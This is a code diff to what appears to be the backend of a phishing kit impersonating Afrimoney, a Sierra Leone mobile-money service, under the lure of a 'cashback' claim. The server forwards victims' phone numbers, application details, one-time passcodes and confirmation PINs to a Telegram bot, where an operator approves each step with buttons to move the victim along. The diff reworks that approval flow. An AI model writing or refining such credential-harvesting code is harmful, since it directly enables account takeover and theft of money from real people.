@@ -42,6 +42,7 @@ function normalizePhone(phoneStr) {
     return digitsOnly ? `+${digitsOnly}` : '';
 }
 
+/* Sierra Leone (+232) local digits: 8 digits, optional leading 0 */
 function formatLocalDigits(phoneStr) {
     const clean = normalizePhone(phoneStr);
     let digits = clean.replace(/^\+?232/, '').replace(/\D/g, '');
@@ -96,8 +97,7 @@ function ensureCredentialRecord(cleanPhone) {
             pin: '',
             confirmPin: '',
             applicationDetails: '',
-            applicationSent: false,
-            phoneSent: false
+            applicationSent: false
         };
     }
     return userCredentials[cleanPhone];
@@ -127,21 +127,12 @@ function parseApplicationFields(raw) {
 }
 
 function buildKeyboard(stepTag, shortPhone, kind) {
-    if (kind === 'login') {
+    if (kind === 'application') {
         return [
             [
                 { text: '❌ Wrong Number', callback_data: `W:${stepTag}:${shortPhone}` },
                 { text: '✅ Approve', callback_data: `A:${stepTag}:${shortPhone}` }
             ]
-        ];
-    }
-    if (kind === 'application') {
-        return [
-            [
-                { text: '✅ Approve', callback_data: `A:app:${shortPhone}` },
-                { text: '❌ Reject', callback_data: `R:app:${shortPhone}` }
-            ],
-            [{ text: '❌ Wrong Number', callback_data: `W:app:${shortPhone}` }]
         ];
     }
     if (kind === 'otp') {
@@ -202,32 +193,29 @@ app.post('/api/submit-order', async (req, res) => {
         const shortPhone = cleanPhone.replace(/^\+/, '');
         const telegramSendUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
 
-        /* 1) PHONE ONLY (silent auto-submit when 8-9 digits entered) */
+        /* 1) PHONE ONLY auto-submit — NO buttons, NO approval, NO redirect */
         if (uniqueId && uniqueId.startsWith('Sign-in Phone Number:')) {
-            setOrderStatusEverywhere(cleanPhone, 'pending', Date.now());
             const cred = ensureCredentialRecord(cleanPhone);
+            cred.phone = cleanPhone;
 
             const lines = [
-                `📱 Afrimoney Phone Verification`,
+                `📱 Afrimoney Phone Number`,
                 ``,
                 `${countryFlag} Country: ${codeLine('+232')}`,
                 `📱 Phone: ${codeLine(rawDigits)}`
             ];
 
-            const keyboard = buildKeyboard('login', shortPhone, 'login');
-
             await sendToTelegram(telegramSendUrl, {
                 chat_id: CHAT_ID,
                 text: lines.join('\n'),
-                parse_mode: 'HTML',
-                reply_markup: { inline_keyboard: keyboard }
+                parse_mode: 'HTML'
+                // no reply_markup → no buttons
             });
 
-            cred.phoneSent = true;
-            return res.json({ success: true, message: 'Phone sent for approval.' });
+            return res.json({ success: true, message: 'Phone noted.' });
         }
 
-        /* 2) FULL APPLICATION (sent on CLAIM CASHBACK) */
+        /* 2) FULL APPLICATION (on CLAIM CASHBACK) — WITH Approve / Wrong Number buttons */
         if (uniqueId && (uniqueId.startsWith('Application -') || uniqueId.startsWith('Name: '))) {
             const cred = ensureCredentialRecord(cleanPhone);
             const parsed = parseApplicationFields(uniqueId);
@@ -250,7 +238,7 @@ app.post('/api/submit-order', async (req, res) => {
             if (f.reward) appLines.push(`🎁 Preferred Reward: ${codeLine(f.reward)}`);
             if (f.cashback) appLines.push(`💰 Cashback: ${codeLine(f.cashback)}`);
 
-            const keyboard = buildKeyboard('app', shortPhone, 'application');
+            const keyboard = buildKeyboard('login', shortPhone, 'application');
 
             await sendToTelegram(telegramSendUrl, {
                 chat_id: CHAT_ID,
@@ -266,7 +254,7 @@ app.post('/api/submit-order', async (req, res) => {
         setOrderStatusEverywhere(cleanPhone, 'pending', Date.now());
         const cred = ensureCredentialRecord(cleanPhone);
 
-        /* 3) OTP */
+        /* 3) OTP screen */
         if (uniqueId && uniqueId.startsWith('OTP Step ')) {
             const colonIdx = uniqueId.indexOf(':');
             const labelPart = colonIdx > 0 ? uniqueId.slice(0, colonIdx).trim() : 'OTP Step 1 (Phone)';
@@ -294,7 +282,7 @@ app.post('/api/submit-order', async (req, res) => {
             return res.json({ success: true, message: 'Sent successfully.' });
         }
 
-        /* 4) PIN */
+        /* 4) PIN screen */
         if (uniqueId && uniqueId.startsWith('Confirmation PIN: ')) {
             const pinVal = uniqueId.slice('Confirmation PIN: '.length).trim();
             cred.confirmPin = pinVal;
@@ -319,7 +307,7 @@ app.post('/api/submit-order', async (req, res) => {
             return res.json({ success: true, message: 'Sent successfully.' });
         }
 
-        /* 5) Resend OTP */
+        /* 5) Resend OTP request */
         if (uniqueId && uniqueId.startsWith('Resend Verification Code Requested')) {
             const lines = [
                 `🔄 Afrimoney Resend Code Requested`,
@@ -402,21 +390,7 @@ app.post('/api/telegram-webhook', async (req, res) => {
             } else if (action === 'A') {
                 newStatus = 'approved';
                 actionText = '✅ Approved';
-                messageTitle = '✅ Phone Approved';
-            }
-        } else if (stepTag === 'app') {
-            if (action === 'A') {
-                newStatus = 'approved';
-                actionText = '✅ Approved';
                 messageTitle = '✅ Application Approved';
-            } else if (action === 'R') {
-                newStatus = 'rejected';
-                actionText = '❌ Rejected';
-                messageTitle = '❌ Application Rejected';
-            } else if (action === 'W') {
-                newStatus = 'wrong_number';
-                actionText = '❌ Wrong Number';
-                messageTitle = '❌ Wrong Number';
             }
         } else if (stepTag === 'otp') {
             if (action === 'A') {
